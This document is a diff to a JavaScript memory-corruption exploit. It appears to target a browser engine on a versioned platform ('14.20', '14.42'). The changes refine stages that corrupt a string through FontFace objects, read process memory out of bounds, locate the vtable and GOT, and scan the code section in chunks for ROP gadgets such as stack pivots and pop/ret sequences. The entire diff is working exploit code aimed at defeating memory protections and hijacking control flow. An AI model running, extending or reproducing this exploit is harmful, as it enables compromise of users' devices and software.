@@ -23,13 +23,16 @@
 //#region constants
 const FR_MAX_CYCLES = 256;
 const PAGE_SIZE = 0x1000;
-// Text/gadget scan window: VT - 0x7000000 .. VT - 0x100000 (111 MiB).
-// 14.20 VT RVA is 0x71a08f0. 14.42 is expected to keep VT at least that far
-// from the image base; a smaller RVA would make the first chunk read below
-// the image. The scan is aborted if the cycle budget is too small.
-const TEXT_SCAN_BACK_START = 0x7000000;
-const TEXT_SCAN_BACK_END = 0x100000;
-const TEXT_SCAN_CHUNK = 0x800000;
+// The Stage-2 corrupted string has m_length ~0x10FFFF, so one P45 redirect
+// can read at most 0x100000 bytes safely.
+const TEXT_SCAN_CHUNK = 0x100000;
+// Text window A: around the clientAP vtable slot 4 code pointer
+// (14.20 slot4 = module+0x4021750; pop/ret/store gadgets are within +-3 MiB).
+const SLOT4_WIN_BACK = 0x400000;
+const SLOT4_WIN_FWD = 0x1000000;
+// Text window B: end of text near VT (14.20 pivot/capture at VT-0x6c86f5).
+const TAIL_WIN_START = 0xc00000;
+const TAIL_WIN_END = 0x400000;
 // GOT window: VT + 0x100000 .. VT + 0x400000 (3 MiB). 14.20 GOT is at
 // VT + 0x1cf000; the chain reads up to +0x4fd0 from there.
 const GOT_WIN_BACK = 0x100000;
@@ -326,6 +329,7 @@ function fr_read_qword(address, label) {
 
 //#region stage 1/2
 function fr_init_stage_one() {
+  fr_stage = 1;
   const face1 = new FontFace('FR1', 'local(serif)');
   face1.loaded;
   document.fonts.add(face1);
@@ -368,6 +372,7 @@ function fr_init_stage_one() {
 }
 
 function fr_init_stage_two() {
+  fr_stage = 2;
   const face2 = new FontFace('FR2', 'local(serif)', { unicodeRange: 'U+2-10FFFF' });
   face2.loaded;
   document.fonts.add(face2);
@@ -471,17 +476,35 @@ async function fr_read_chain() {
       let keyCount = 0;
       let tableSize = 0;
       let tableFirst = '';
+      let tableEntries = 0;
       if (libLike && fr_is_heap(otl, oth)) {
         const otAbs = fr_ptr(otl, oth);
         const hdr = fr_read_memory(otAbs - 16, 16, 'OBS-HDR-' + bi);
+        const deletedCount = rd_u32(hdr, 0);
         keyCount = rd_u32(hdr, 4);
+        const tableSizeMask = rd_u32(hdr, 8);
         tableSize = rd_u32(hdr, 12);
-        const hdrOk = keyCount >= 1 && keyCount <= 8 && tableSize >= 2 && tableSize <= 256 && (tableSize & (tableSize - 1)) === 0;
+        const hdrOk =
+          deletedCount <= 256 &&
+          keyCount >= 1 &&
+          keyCount <= 8 &&
+          tableSize >= 2 &&
+          tableSize <= 256 &&
+          (tableSize & (tableSize - 1)) === 0 &&
+          tableSizeMask === tableSize - 1;
         if (hdrOk) {
-          const first = fr_read_qword(otAbs, 'OBS-BUCKET0-' + bi);
-          const fp = fr_parts(first);
-          tableFirst = hex64(first) + (fr_is_heap(fp.lo, fp.hi) ? ':heap' : ':bad');
-          if (fr_is_heap(fp.lo, fp.hi)) tableOk = 1;
+          const ent = fr_read_memory(otAbs, 64, 'OBS-BUCKET0-' + bi);
+          let firstHeap = 0;
+          for (let ei = 0; ei < 8; ei++) {
+            const ev = rd_u64(ent, ei * 8);
+            const ep = fr_parts(ev);
+            if (fr_is_heap(ep.lo, ep.hi)) {
+              tableEntries++;
+              if (!firstHeap) firstHeap = ev;
+            }
+          }
+          tableFirst = firstHeap ? hex64(firstHeap) + ':heap' : 'none';
+          if (tableEntries >= 1) tableOk = 1;
         }
       }
       fr_log(
@@ -493,6 +516,7 @@ async function fr_read_chain() {
           '|obsTable=' + fr_ptr_text(otl, oth) +
           '|keys=' + keyCount +
           '|size=' + tableSize +
+          '|ent=' + tableEntries +
           '|tableOk=' + tableOk +
           '|first=' + tableFirst,
       );
@@ -653,7 +677,7 @@ async function fr_finish_init() {
     const apDelta = fr_client_ap && fr_fake_client_vt ? fr_client_ap - fr_fake_client_vt : 0;
     fr_log(
       'MEASURE-RELATIONS',
-      'clientAP-vt(fake)=0x' + apDelta.toString(16) +
+      'clientAP-fakeVt=' + offhex(apDelta) +
         '|clientAPDelta=' + offhex(fr_client_ap - vt) +
         '|fakeClientVtDelta=' + offhex(fr_fake_client_vt - vt) +
         '|functionApDelta=' + offhex(fr_function_ap - vt) +
@@ -675,33 +699,50 @@ async function fr_finish_init() {
 function fr_scan_got() {
   const vt = fr_vt_num();
   const winStart = vt + GOT_WIN_BACK;
-  fr_sync_redirect(winStart, 'GOT-WIN');
+  const chunk = Math.min(TEXT_SCAN_CHUNK, Number(fr_corrupted.length) || TEXT_SCAN_CHUNK);
+  const chunks = Math.ceil(GOT_WIN_LEN / chunk);
   const ext = [];
   let moduleCount = 0;
   let nonzero = 0;
   let total = 0;
   let bestCluster = null;
-  for (let o = 0; o + 8 <= GOT_WIN_LEN; o += 8) {
-    const v =
-      (fr_corrupted.charCodeAt(o) & 255) |
-      ((fr_corrupted.charCodeAt(o + 1) & 255) << 8) |
-      ((fr_corrupted.charCodeAt(o + 2) & 255) << 16) |
-      ((fr_corrupted.charCodeAt(o + 3) & 255) << 24);
-    const hi =
-      (fr_corrupted.charCodeAt(o + 4) & 255) |
-      ((fr_corrupted.charCodeAt(o + 5) & 255) << 8) |
-      ((fr_corrupted.charCodeAt(o + 6) & 255) << 16) |
-      ((fr_corrupted.charCodeAt(o + 7) & 255) << 24);
-    const value = (hi >>> 0) * 4294967296 + (v >>> 0);
-    if (value === 0) continue;
-    nonzero++;
-    if (fr_is_module_like(value)) {
-      moduleCount++;
-      continue;
+  for (let ci = 0; ci < chunks; ci++) {
+    const off = ci * chunk;
+    const len = Math.min(chunk, GOT_WIN_LEN - off);
+    if (fr_stage + 3 + 4 > FR_MAX_CYCLES) {
+      fr_log('MEASURE-GOT-SKIP', 'cycleBudget|stage=' + fr_stage + '|idx=' + ci + '/' + chunks + '|max=' + FR_MAX_CYCLES);
+      break;
     }
-    if (fr_is_lib_ptr(value)) {
-      ext.push({ slot: GOT_WIN_BACK + o, value: value });
+    fr_sync_redirect(winStart + off, 'GOT-WIN-' + ci);
+    for (let j = 0; j + 8 <= len; j += 8) {
+      const v =
+        (fr_corrupted.charCodeAt(j) & 255) |
+        ((fr_corrupted.charCodeAt(j + 1) & 255) << 8) |
+        ((fr_corrupted.charCodeAt(j + 2) & 255) << 16) |
+        ((fr_corrupted.charCodeAt(j + 3) & 255) << 24);
+      const hi =
+        (fr_corrupted.charCodeAt(j + 4) & 255) |
+        ((fr_corrupted.charCodeAt(j + 5) & 255) << 8) |
+        ((fr_corrupted.charCodeAt(j + 6) & 255) << 16) |
+        ((fr_corrupted.charCodeAt(j + 7) & 255) << 24);
+      const value = (hi >>> 0) * 4294967296 + (v >>> 0);
+      if (value === 0) continue;
+      nonzero++;
+      if (fr_is_module_like(value)) {
+        moduleCount++;
+        continue;
+      }
+      if (fr_is_lib_ptr(value)) {
+        ext.push({ slot: GOT_WIN_BACK + off + j, value: value });
+      }
     }
+    fr_log(
+      'MEASURE-GOT-CHUNK',
+      'idx=' + ci + '/' + chunks +
+        '|slotDelta=0x' + (GOT_WIN_BACK + off).toString(16) +
+        '|len=0x' + len.toString(16) +
+        '|cycles=' + fr_stage,
+    );
   }
   total = ext.length;
   fr_log(
@@ -709,6 +750,8 @@ function fr_scan_got() {
     'vt=' + hex64(vt) +
       '|winDelta=0x' + GOT_WIN_BACK.toString(16) +
       '|len=0x' + GOT_WIN_LEN.toString(16) +
+      '|chunk=0x' + chunk.toString(16) +
+      '|chunks=' + chunks +
       '|nonzero=' + nonzero +
       '|moduleLike=' + moduleCount +
       '|ext=' + total +
@@ -806,25 +849,7 @@ function fr_ctx_hex(off, patLen, len) {
 
 function fr_scan_text() {
   const vt = fr_vt_num();
-  const scanAbs = vt - TEXT_SCAN_BACK_START;
-  const scanSize = TEXT_SCAN_BACK_START - TEXT_SCAN_BACK_END;
-  const chunksTotal = Math.ceil(scanSize / TEXT_SCAN_CHUNK);
-  const cyclesNeeded = chunksTotal * 3;
-  fr_log(
-    'MEASURE-TEXT-SCAN',
-    'vt=' + hex64(vt) +
-      '|startDelta=-0x' + TEXT_SCAN_BACK_START.toString(16) +
-      '|endDelta=-0x' + TEXT_SCAN_BACK_END.toString(16) +
-      '|size=0x' + scanSize.toString(16) +
-      '|chunk=0x' + TEXT_SCAN_CHUNK.toString(16) +
-      '|chunks=' + chunksTotal +
-      '|cyclesNeeded=' + cyclesNeeded +
-      '|cycles=' + fr_stage,
-  );
-  if (fr_stage + cyclesNeeded + 4 > FR_MAX_CYCLES) {
-    fr_log('MEASURE-TEXT-SKIP', 'cycleBudget|stage=' + fr_stage + '|need=' + cyclesNeeded + '|max=' + FR_MAX_CYCLES);
-    return;
-  }
+  const chunk = Math.min(TEXT_SCAN_CHUNK, Number(fr_corrupted.length) || TEXT_SCAN_CHUNK);
   const firstMap = new Array(256).fill(null);
   for (let gi = 0; gi < GADGETS.length; gi++) {
     const g = GADGETS[gi];
@@ -835,41 +860,79 @@ function fr_scan_text() {
   }
   let chunks = 0;
   let bytes = 0;
-  for (let off = 0; off < scanSize; off += TEXT_SCAN_CHUNK) {
-    const len = Math.min(TEXT_SCAN_CHUNK, scanSize - off);
-    const addr = scanAbs + off;
-    fr_sync_redirect(addr, 'TEXT-' + chunks);
-    chunks++;
-    const scanEnd = len - 4;
-    for (let i = 0; i < scanEnd; i++) {
-      const b = fr_corrupted.charCodeAt(i) & 255;
-      const cands = firstMap[b];
-      if (!cands) continue;
-      for (let ci = 0; ci < cands.length; ci++) {
-        const g = cands[ci];
-        if (g.count >= g.max) continue;
-        let ok = true;
-        for (let pi = 1; pi < g.pat.length; pi++) {
-          if ((fr_corrupted.charCodeAt(i + pi) & 255) !== g.pat[pi]) {
-            ok = false;
-            break;
+  function scanWindow(label, startAbs, size, note) {
+    if (size <= 0) return;
+    const chunksTotal = Math.ceil(size / chunk);
+    fr_log(
+      'MEASURE-TEXT-WIN',
+      label +
+        '|startDelta=' + offhex(startAbs - vt) +
+        '|endDelta=' + offhex(startAbs + size - vt) +
+        '|size=0x' + size.toString(16) +
+        '|chunk=0x' + chunk.toString(16) +
+        '|chunks=' + chunksTotal +
+        '|cycles=' + fr_stage +
+        (note ? '|' + note : ''),
+    );
+    for (let ci = 0; ci < chunksTotal; ci++) {
+      if (fr_stage + 3 + 4 > FR_MAX_CYCLES) {
+        fr_log('MEASURE-TEXT-SKIP', label + '|cycleBudget|stage=' + fr_stage + '|idx=' + ci + '/' + chunksTotal + '|max=' + FR_MAX_CYCLES);
+        return;
+      }
+      const off = ci * chunk;
+      const len = Math.min(chunk, size - off);
+      const addr = startAbs + off;
+      fr_sync_redirect(addr, 'TEXT-' + label + '-' + ci);
+      chunks++;
+      const scanEnd = len - 4;
+      for (let i = 0; i < scanEnd; i++) {
+        const b = fr_corrupted.charCodeAt(i) & 255;
+        const cands = firstMap[b];
+        if (!cands) continue;
+        for (let gi = 0; gi < cands.length; gi++) {
+          const g = cands[gi];
+          if (g.count >= g.max) continue;
+          let ok = true;
+          for (let pi = 1; pi < g.pat.length; pi++) {
+            if ((fr_corrupted.charCodeAt(i + pi) & 255) !== g.pat[pi]) {
+              ok = false;
+              break;
+            }
+          }
+          if (ok) {
+            g.count++;
+            const hitAbs = addr + i;
+            g.hits.push({
+              delta: hitAbs - vt,
+              ctx: fr_ctx_hex(i, g.pat.length, len),
+            });
           }
         }
-        if (ok) {
-          g.count++;
-          const hitAbs = addr + i;
-          g.hits.push({
-            delta: hitAbs - vt,
-            ctx: fr_ctx_hex(i, g.pat.length, len),
-          });
-        }
+      }
+      bytes += len;
+      if (ci === 0 || ci === chunksTotal - 1 || ci % 8 === 7) {
+        fr_log(
+          'MEASURE-TEXT-CHUNK',
+          label +
+            '|idx=' + ci + '/' + chunksTotal +
+            '|delta=' + offhex(addr - vt) +
+            '|len=0x' + len.toString(16) +
+            '|cycles=' + fr_stage,
+        );
       }
     }
-    bytes += len;
-    if (chunks === 1 || chunks === chunksTotal || chunks % 4 === 0) {
-      fr_log('MEASURE-TEXT-CHUNK', 'idx=' + (chunks - 1) + '/' + chunksTotal + '|delta=-0x' + (vt - addr).toString(16) + '|len=0x' + len.toString(16) + '|cycles=' + fr_stage);
-    }
   }
+  if (fr_is_lib_ptr(fr_client_slot4)) {
+    scanWindow(
+      'SLOT4',
+      fr_client_slot4 - SLOT4_WIN_BACK,
+      SLOT4_WIN_BACK + SLOT4_WIN_FWD,
+      'slot4=' + hex64(fr_client_slot4),
+    );
+  } else {
+    fr_log('MEASURE-TEXT-WIN-SKIP', 'SLOT4|slot4=' + hex64(fr_client_slot4));
+  }
+  scanWindow('TAIL', vt - TAIL_WIN_START, TAIL_WIN_START - TAIL_WIN_END, 'vt=' + hex64(vt));
   fr_log('MEASURE-TEXT-DONE', 'bytes=0x' + bytes.toString(16) + '|chunks=' + chunks + '|cycles=' + fr_stage);
   for (let gi = 0; gi < GADGETS.length; gi++) {
     const g = GADGETS[gi];
